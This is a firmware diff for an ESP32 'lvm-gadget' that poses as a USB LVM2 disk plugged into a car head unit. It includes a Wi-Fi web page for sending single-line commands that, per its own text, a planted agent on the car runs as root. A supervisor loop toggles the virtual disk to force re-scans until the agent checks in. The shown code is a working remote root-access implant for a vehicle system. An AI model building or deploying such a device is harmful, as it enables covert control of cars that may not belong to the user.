+<title>lvm-gadget</title>
+<style>
+body{font-family:ui-monospace,Consolas,monospace;margin:12px;background:#0f1115;color:#d8dee9;font-size:13px}
+h3{margin:0 0 8px;font-size:15px}
+.card{background:#171a21;border:1px solid #2a2f3a;border-radius:8px;padding:10px;margin:9px 0}
+input{width:100%;box-sizing:border-box;padding:7px;background:#0b0d11;color:#e5e9f0;border:1px solid #39404d;border-radius:5px;margin:3px 0}
+button{padding:7px 12px;border:1px solid #3a4250;border-radius:5px;background:#202634;color:#dbe2ee;margin:2px 0}
+pre{white-space:pre-wrap;word-break:break-all;background:#0b0d11;padding:9px;min-height:160px;max-height:46vh;overflow:auto;border-radius:5px;border:1px solid #232936;margin:6px 0 0}
+.dim{color:#8b93a1}.ok{color:#7ee787}.bad{color:#ff7b72}
+.row{margin:4px 0}
+.wlist{margin:4px 0;max-height:200px;overflow:auto}
+.wnet{display:flex;justify-content:space-between;gap:8px;padding:6px 8px;margin:3px 0;border:1px solid #2a2f3a;border-radius:6px;background:#12151b;cursor:pointer}
+.wnet:active{background:#1c2230}
+.wnet.sel{border-color:#3e6ae1}
+</style></head><body>
+<h3>lvm-gadget · B_66030</h3>
+<div class="card">
+ <div class="row">STA: <span id="sta" class="dim">loading…</span></div>
+ <div class="row dim" id="ap">AP …</div>
+ <div class="row">控制 token：<code id="tok">…</code></div>
+</div>
+<div class="card">
+ <div class="row dim">root 命令（≤480 字节、单行；车机 agent 以 root 执行）</div>
+ <input id="c" placeholder="id; uname -a; ls -la /" autofocus>
+ <button onclick="run()">run</button>
+ <pre id="o">ready</pre>
+</div>
+<div class="card">
+ <div class="row"><b>Wi-Fi 连接（STA：让电脑经局域网访问本机 / 供自动 fixip）</b></div>
+ <div class="row dim">可连接任意 2.4GHz Wi-Fi（不限于预设热点）；点扫描结果自动填入 SSID。</div>
+ <button onclick="scanWifi()" id="btnScan">扫描附近 Wi-Fi</button>
+ <div id="wifiList" class="wlist"></div>
+ <input id="ssid" placeholder="SSID（点扫描结果填入，也可手打；留空表示不修改）">
+ <input id="pass" placeholder="密码（开放网络留空）">
+ <button onclick="saveWifi()">保存并连接</button>
+ <button onclick="forgetWifi()">忘记 Wi-Fi</button>
+ <button onclick="rotateTok()">重置控制 token</button>
+ <div class="row dim" id="msg"></div>
+</div>
+<div class="card">
+ <div class="row dim">从局域网（STA）打开本页时需填写 token；AP 打开会自动填充。</div>
+ <input id="tin" placeholder="粘贴 token">
+ <button onclick="setTok()">使用该 token</button>
+</div>
+<script>
+let TOK = {{TOKEN_JSON}};
+try { if (!TOK) TOK = localStorage.getItem('lgTok') || ''; } catch (e) {}
+function showTok(){ document.getElementById('tok').textContent = TOK || '(none)'; document.getElementById('tin').value = TOK || ''; }
+showTok();
+function withTok(path){ return path + (path.indexOf('?') >= 0 ? '&' : '?') + 't=' + encodeURIComponent(TOK || ''); }
+function setTok(){ TOK = document.getElementById('tin').value.trim(); try { localStorage.setItem('lgTok', TOK); } catch(e){} showTok(); refresh(); }
+async function apiText(path){
+  const r = await fetch(withTok(path));
+  const t = await r.text();
+  if (r.status === 403) throw new Error('403 forbidden：token 不正确或未提供');
+  if (!r.ok) throw new Error('HTTP ' + r.status + ' ' + t);
+  return t;
+}
+async function refresh(){
+  try {
+    const j = JSON.parse(await apiText('/'));
+    document.getElementById('sta').innerHTML = j.sta_connected
+      ? '<span class="ok">已连接 ' + j.sta_ip + '</span> · ' + (j.sta_ssid || '?') + ' · rssi ' + j.rssi + ' dBm · ' + j.host
+      : '<span class="bad">未连接</span>（请在下方扫描/选择 Wi-Fi）';
+    document.getElementById('ap').textContent = 'AP ' + j.ap_ip + ' · reads=' + j.reads + ' writes=' + j.writes +
+      ' sector0=' + j.read_sector0 + ' label=' + j.read_label + ' mda=' + j.read_mda +
+      ' cmd_id=' + j.cmd_id + ' out_len=' + j.out_len + ' uptime=' + j.uptime + 's fw=' + (j.fw || '?');
+  } catch (e) {
+    document.getElementById('sta').textContent = 'status error: ' + e.message;
+  }
+}
+setInterval(refresh, 3000);
+refresh();
+let busy = false;
+async function run(){
+  const c = document.getElementById('c').value;
+  if (!c || busy) return;
+  busy = true;
+  const o = document.getElementById('o');
+  o.textContent = 'pending...';
+  try {
+    const r = await fetch(withTok('/cmd?x=' + encodeURIComponent(c)));
+    const t = await r.text();
+    if (!r.ok) { o.textContent = 'cmd error: HTTP ' + r.status + ' ' + t; busy = false; return; }
+  } catch (e) { o.textContent = 'cmd error: ' + e.message; busy = false; return; }
+  let n = 0;
+  function poll(){
+    fetch(withTok('/out')).then(r => r.text()).then(t => {
+      if (t.indexOf('STATUS=done') === 0) { o.textContent = t; busy = false; }
+      else if (n++ < 300) setTimeout(poll, 500);
+      else { o.textContent = 'timeout\n' + t; busy = false; }
+    }).catch(e => {
+      if (n++ < 300) setTimeout(poll, 500);
+      else { o.textContent = 'out error: ' + e.message; busy = false; }
+    });
+  }
+  setTimeout(poll, 800);
+}
+document.getElementById('c').addEventListener('keydown', e => { if (e.key === 'Enter') run(); });
+async function cfg(fields){
+  const body = new URLSearchParams(fields);
+  const r = await fetch(withTok('/config'), {method:'POST', body: body});
+  const t = await r.text();
+  if (!r.ok) throw new Error('HTTP ' + r.status + ' ' + t);
+  const j = JSON.parse(t);
+  if (j.token) { TOK = j.token; try { localStorage.setItem('lgTok', TOK); } catch(e){} showTok(); }
+  return j;
+}
+function note(t, ok){ const m = document.getElementById('msg'); m.textContent = t; m.className = 'row ' + (ok ? 'ok' : 'bad'); }
+function renderWifiList(nets){
+  const box = document.getElementById('wifiList');
+  const cur = document.getElementById('ssid').value.trim();
+  if (!nets.length) { box.innerHTML = '<div class="row dim">没有扫到网络：确认热点是 2.4GHz 且在范围内</div>'; return; }
+  box.innerHTML = '';
+  nets.forEach(n => {
+    const d = document.createElement('div');
+    d.className = 'wnet' + (n.ssid === cur ? ' sel' : '');
+    const a = document.createElement('span');
+    a.textContent = (n.sec ? '🔒 ' : '') + n.ssid;
+    const b = document.createElement('span');
+    b.className = 'dim';
+    b.textContent = n.rssi + ' dBm · ch' + n.ch;
+    d.appendChild(a); d.appendChild(b);
+    d.onclick = () => {
+      document.getElementById('ssid').value = n.ssid;
+      box.querySelectorAll('.wnet').forEach(e => e.classList.remove('sel'));
+      d.classList.add('sel');
+      document.getElementById('pass').focus();
+      note('已选择：' + n.ssid + '（输入密码后点「保存并连接」）', true);
+    };
+    box.appendChild(d);
+  });
+}
+async function scanWifi(){
+  const box = document.getElementById('wifiList');
+  const btn = document.getElementById('btnScan');
+  btn.disabled = true;
+  box.innerHTML = '<div class="row dim">扫描中…（约 2~5 秒）</div>';
+  try {
+    let sj;
+    try {
+      sj = JSON.parse(await apiText('/scan?start=1'));
+    } catch (e) {
+      box.innerHTML = '<div class="row bad">扫描请求失败: ' + e.message + '（AP 可能瞬断，请再点一次「扫描附近 Wi-Fi」）</div>';
+      return;
+    }
+    if (sj.started === false) {
+      box.innerHTML = '<div class="row bad">扫描启动失败 (raw=' + sj.raw + ')：稍等几秒重试</div>';
+      return;
+    }
+    for (let i = 0; i < 40; i++) {
+      await new Promise(r => setTimeout(r, 500));
+      let j;
+      try { j = JSON.parse(await apiText('/scan')); } catch (e) { continue; }
+      if (j.status === 'running') continue;
+      if (j.ok === false || j.status === 'failed') {
+        box.innerHTML = '<div class="row bad">扫描失败 (raw=' + j.raw + ')：稍后再试</div>';
+        return;
+      }
+      renderWifiList(j.networks || []);
+      return;
+    }
+    box.innerHTML = '<div class="row bad">扫描超时：再点一次「扫描附近 Wi-Fi」</div>';
+  } finally { btn.disabled = false; }
+}
+async function saveWifi(){
+  const ssid = document.getElementById('ssid').value.trim();
+  if (!ssid) { note('SSID 不能为空（要清空 Wi-Fi 请点「忘记 Wi-Fi」）', false); return; }
+  try {
+    await cfg({ssid: ssid, pass: document.getElementById('pass').value});
+    note('已保存，正在连接 ' + ssid + ' …', true);
+    for (let i = 0; i < 15; i++) {
+      await new Promise(r => setTimeout(r, 1000));
+      try {
+        const j = JSON.parse(await apiText('/'));
+        if (j.sta_connected && j.sta_ssid === ssid) {
+          note('已连接 ' + ssid + ' → ' + j.sta_ip + '（rssi ' + j.rssi + ' dBm）', true);
+          refresh();
+          return;
+        }
+      } catch (e) {}
+    }
+    note('已保存，但 15 秒内没连上：请检查密码 / 热点必须是 2.4GHz / 信号', false);
+  } catch (e) { note('保存失败: ' + e.message, false); }
+  refresh();
+}
+async function forgetWifi(){
+  try { await cfg({forget: '1'}); note('已忘记 Wi-Fi', true); } catch (e) { note('失败: ' + e.message, false); }
+  refresh();
+}
+async function rotateTok(){
+  if (!confirm('重置控制 token？电脑端需要填写新的 token。')) return;
+  try { await cfg({gen_token: '1'}); note('token 已重置', true); } catch (e) { note('失败: ' + e.message, false); }
+}
+</script></body></html>)HTML";
+
+static void handleUi() {
+  String page = UI_PAGE;
+  String tokJson = is_ap_client() ? ("\"" + g_token + "\"") : String("");
+  page.replace("{{TOKEN_JSON}}", tokJson);
+  server.send(200, "text/html; charset=utf-8", page);
+}
+
+// ------------------------- supervisors -------------------------
+
+// F1: keep the STA link alive (reconnect every 10s while disconnected).
+static void sta_supervise() {
+  if (g_sta_ssid.length() == 0) return;
+  uint32_t now = millis();
+  if ((uint32_t)(now - g_sta_last_try) < 10000u) return;
+  g_sta_last_try = now;
+  if (WiFi.status() != WL_CONNECTED) {
+    WiFi.reconnect();
+  }
+}
+
+static bool agent_alive_now(uint32_t *age_ms) {
+  uint32_t last;
+  portENTER_CRITICAL(&g_mux);
+  last = g_agent_last_ms;
+  portEXIT_CRITICAL(&g_mux);
+  uint32_t age = (last == 0) ? 0xffffffffu : (uint32_t)(millis() - last);
+  if (age_ms) *age_ms = age;
+  return (last != 0) && (age < 6000u);
+}
+
+// F6: if the car scanned the PV but no agent heartbeat arrives, try to force a
+// re-enumeration by toggling media present (limited attempts, growing backoff).
+static void agent_retrigger_supervise() {
+  uint32_t age_ms = 0;
+  if (agent_alive_now(&age_ms)) return;
+  bool scanned;
+  portENTER_CRITICAL(&g_mux);
+  scanned = g_read_mda;
+  portEXIT_CRITICAL(&g_mux);
+  uint32_t now = millis();
+  if (now < (scanned ? 45000u : 60000u)) return;   // grace period after boot
+  if (g_replug_count >= 6u) return;
+  uint32_t backoff = 15000u + g_replug_count * 15000u;
+  if (g_last_replug_try != 0 && (uint32_t)(now - g_last_replug_try) < backoff) return;
+  g_last_replug_try = now;
+  g_replug_count++;
+  MSC.mediaPresent(false);
+  delay(1200);
+  MSC.mediaPresent(true);
+}
+
+// ------------------------- setup / loop -------------------------
+
+void setup() {
+  memset(g_cmd_sector, ' ', sizeof(g_cmd_sector));
+  g_cmd_sector[0] = '\n';
+  memset(g_out, 0, sizeof(g_out));
+  memset(g_stat, 0, sizeof(g_stat));
+
+  load_config();
+  rebuild_agent_script();
+
+  MSC.vendorID("ESP32");
+  MSC.productID("LVM2-PV-Debug");
+  MSC.productRevision("1.0");
+  MSC.onRead(msc_read);
+  MSC.onWrite(msc_write);
+  MSC.onStartStop(msc_start_stop);
+  MSC.mediaPresent(true);
+  MSC.isWritable(true);
+  MSC.begin(BLOCK_COUNT, SECTOR_SIZE);   // stores geometry; must precede USB.begin()
+  USB.begin();
+
+  WiFi.persistent(false);
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.setHostname(MDNS_NAME);
+  WiFi.softAP(AP_SSID, AP_PASS);
+  WiFi.setAutoReconnect(true);
+  WiFi.setSleep(false);
+  if (g_sta_ssid.length()) {
+    WiFi.begin(g_sta_ssid.c_str(), g_sta_pass.length() ? g_sta_pass.c_str() : NULL);
+  }
+  if (MDNS.begin(MDNS_NAME)) {
+    MDNS.addService("http", "tcp", 80);
+  }
+
+  // WebServer only stores headers explicitly registered here (otherwise custom
+  // headers are skipped during parsing and header("X-Gadget-Token") is empty).
+  static const char *kCollectHeaders[] = {"X-Gadget-Token"};
+  server.collectHeaders(kCollectHeaders, 1);
+
+  server.on("/", handleRoot);
+  server.on("/events", handleEvents);
+  server.on("/cmd", handleCmd);
+  server.on("/out", handleOut);
+  server.on("/ui", handleUi);
+  server.on("/reset", handleReset);
+  server.on("/token", handleToken);
+  server.on("/config", handleConfig);
+  server.on("/scan", handleScan);
+  server.onNotFound([]() { server.send(404, "text/plain", "not found\n"); });
+  server.begin();
+}
+
+void loop() {
+  server.handleClient();
+  sta_supervise();
+  agent_retrigger_supervise();
+  delay(2);
+}
